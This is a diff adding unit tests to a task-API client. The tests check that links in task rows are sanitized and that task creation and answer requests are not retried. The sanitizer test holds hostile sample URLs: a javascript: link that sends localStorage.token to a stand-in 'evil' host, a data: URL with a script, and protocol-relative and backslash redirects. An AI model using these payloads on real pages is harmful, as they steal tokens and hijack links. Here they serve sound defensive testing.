@@ -258,3 +258,42 @@ describe('client calls', () => {
     expect(JSON.parse(fetchMock.mock.calls[1][1].body)).toEqual({ approved: false, text: 'Not yet' })
   })
 })
+
+describe('links in task rows (outputs and files)', () => {
+  it('keeps http(s) and same-site paths, and drops script and protocol-relative links', () => {
+    const row = taskRowFromWire({
+      id: 't9',
+      thread_id: 'th',
+      status: 'completed',
+      outputs: [
+        { kind: 'lesson', id: 'ok', title: 'ok', url: 'https://z/l1' },
+        { kind: 'lesson', id: 'js', title: 'js', url: "javascript:fetch('//evil/?'+localStorage.token)" },
+        { kind: 'asset', id: 'pr', title: 'pr', url: '//evil.example/x' },
+      ],
+      files: [
+        { name: 'a.json', size: 1, mime: 'application/json', url: 'https://bucket.example/a?sig=1' },
+        { name: 'local.md', size: 1, mime: 'text/markdown', url: '/v1/artifacts/local.md' },
+        { name: 'bad.html', size: 1, mime: 'text/html', url: 'data:text/html,<script>alert(1)</script>' },
+        { name: 'bs.html', size: 1, mime: 'text/html', url: '/\\evil.example' },
+      ],
+    })
+    expect(row.outputs.map((o) => [o.id, o.url])).toEqual([['ok', 'https://z/l1'], ['js', ''], ['pr', '']])
+    expect(row.files.map((f) => f.name)).toEqual(['a.json', 'local.md'])
+  })
+})
+
+describe('starting and answering are sent once', () => {
+  it('does not retry POST /v1/tasks when the reply is lost', async () => {
+    const client = new DistriClient({ baseUrl: BASE_URL, headers: { Authorization: 'Bearer t' }, retryAttempts: 3, retryDelay: 1 })
+    fetchMock.mockRejectedValue(new TypeError('network reply lost'))
+    await expect(client.createTask({ kind: 'create_lessons', inputs: {} })).rejects.toBeTruthy()
+    expect(fetchMock).toHaveBeenCalledTimes(1)
+  })
+
+  it('does not retry an answer, so one that went through is never turned into a 409', async () => {
+    const client = new DistriClient({ baseUrl: BASE_URL, headers: { Authorization: 'Bearer t' }, retryAttempts: 3, retryDelay: 1 })
+    fetchMock.mockRejectedValue(new TypeError('network reply lost'))
+    await expect(client.answerQuestion('call-1', { text: 'yes' })).rejects.toBeTruthy()
+    expect(fetchMock).toHaveBeenCalledTimes(1)
+  })
+})
